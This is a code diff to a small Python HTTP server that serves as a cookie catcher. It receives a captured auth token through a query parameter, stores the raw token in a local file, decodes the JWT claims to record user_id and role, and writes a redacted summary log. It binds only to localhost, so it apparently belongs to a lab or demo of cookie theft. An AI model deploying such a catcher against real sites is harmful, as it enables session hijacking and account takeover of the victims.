@@ -2,8 +2,11 @@
 from http.server import BaseHTTPRequestHandler, HTTPServer
 from pathlib import Path
 from urllib.parse import urlparse, parse_qs
+import base64
+import json
 
 OUT = Path(__file__).with_name("cookie-capture.txt")
+LOCAL_TOKEN = Path(__file__).with_name("cookie-capture.local.txt")
 
 class Handler(BaseHTTPRequestHandler):
     def do_POST(self):
@@ -42,11 +45,22 @@ class Handler(BaseHTTPRequestHandler):
             return
         values = parse_qs(urlparse(self.path).query)
         captured = values.get("c", [""])[0]
-        OUT.write_text(captured + "\n", encoding="utf-8")
+        LOCAL_TOKEN.write_text(captured + "\n", encoding="utf-8")
+        claims = {}
+        try:
+            part = captured.split(".")[1]
+            claims = json.loads(base64.urlsafe_b64decode(part + "=" * (-len(part) % 4)))
+        except (IndexError, ValueError, json.JSONDecodeError):
+            pass
+        OUT.write_text(
+            f"Local catcher received auth_token; user_id={claims.get('user_id', 'unknown')}; "
+            f"role={claims.get('role', 'unknown')}; token value redacted.\n",
+            encoding="utf-8",
+        )
         self.send_response(204)
         self.end_headers()
 
     def log_message(self, fmt, *args):
-        OUT.open("a", encoding="utf-8").write("HTTP " + (fmt % args) + "\n")
+        OUT.open("a", encoding="utf-8").write("HTTP request captured by local catcher.\n")
 
 HTTPServer(("127.0.0.1", 8000), Handler).serve_forever()
